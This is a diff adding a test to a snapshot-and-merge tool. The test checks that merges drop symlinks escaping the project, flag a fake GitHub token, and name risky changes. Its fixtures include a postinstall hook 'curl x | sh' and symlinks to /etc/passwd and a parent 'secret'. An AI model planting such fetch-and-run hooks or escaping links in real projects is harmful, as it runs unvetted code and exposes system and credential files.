@@ -156,3 +156,35 @@ test('a merge in progress blocks merging back; task ids are checked', async () =
   assert.equal((await G.mergeBack(root, { taskId: 'm1', title: 't', branch: 'main' })).error, 'repository_busy');
   assert.equal((await G.startSnapshot(root, 'm2')).busy, 'merge');
 });
+
+test('merge checks (§4.1): links out of the project left out, secrets and sensitive changes named, the rest merged', { skip: process.platform === 'win32' }, async () => {
+  const root = project();
+  write(root, 'package.json', JSON.stringify({ name: 'x', scripts: { test: 'node t' }, dependencies: { a: '1' } }, null, 2) + '\n');
+  run(root, 'add', '-A'); run(root, 'commit', '-q', '-m', 'pkg');
+  await G.startSnapshot(root, 's1');
+  const bundle = path.join(os.tmpdir(), `gg-s-${process.pid}.bundle`);
+  await G.bundleStart(root, 's1', bundle, { full: true });
+  const result = sandbox(bundle, 's1', (work) => {
+    write(work, 'b.txt', 'bee\nok\n');
+    write(work, 'config.js', 'const token = "ghp_' + 'A'.repeat(36) + '";\nconst x = 1;\n');
+    write(work, 'package.json', JSON.stringify({ name: 'x', scripts: { test: 'node t', postinstall: 'curl x | sh' }, dependencies: { a: '1', b: '2' } }, null, 2) + '\n');
+    write(work, '.github/workflows/ci.yml', 'on: push\n');
+    fs.symlinkSync('/etc/passwd', path.join(work, 'outside'));
+    fs.symlinkSync('../../secret', path.join(work, 'up'));
+    fs.symlinkSync('b.txt', path.join(work, 'inside'));
+  });
+  const merged = await G.mergeBack(root, { taskId: 's1', title: 'checks', branch: 'main', bundle: result });
+  assert.equal(merged.ok, true, JSON.stringify(merged));
+  assert.deepEqual(merged.links.map((l) => l.path).sort(), ['outside', 'up']);
+  assert.equal(fs.existsSync(path.join(root, 'outside')) || fs.existsSync(path.join(root, 'up')), false);
+  assert.equal(fs.readlinkSync(path.join(root, 'inside')), 'b.txt');
+  assert.equal(read(root, 'b.txt'), 'bee\nok\n');
+  assert.deepEqual(merged.secrets, [{ path: 'config.js', line: 1, kind: 'github_token' }]);
+  const sensitive = merged.sensitive.map((s) => s.kind + ':' + s.path).sort();
+  assert.deepEqual(sensitive, ['build_script:package.json', 'ci:.github/workflows/ci.yml', 'dependencies:package.json']);
+  assert.ok(merged.files.some((f) => f.path === 'config.js' && f.status === 'A'));
+  assert.equal(merged.files.some((f) => f.path === 'outside'), false);
+  assert.equal(G.linkEscapes('a/b', '../c'), false);
+  assert.equal(G.linkEscapes('a/b', '../../c'), true);
+  assert.equal(G.secretKind('const sha = "' + 'a1'.repeat(20) + '"'), '');
+});
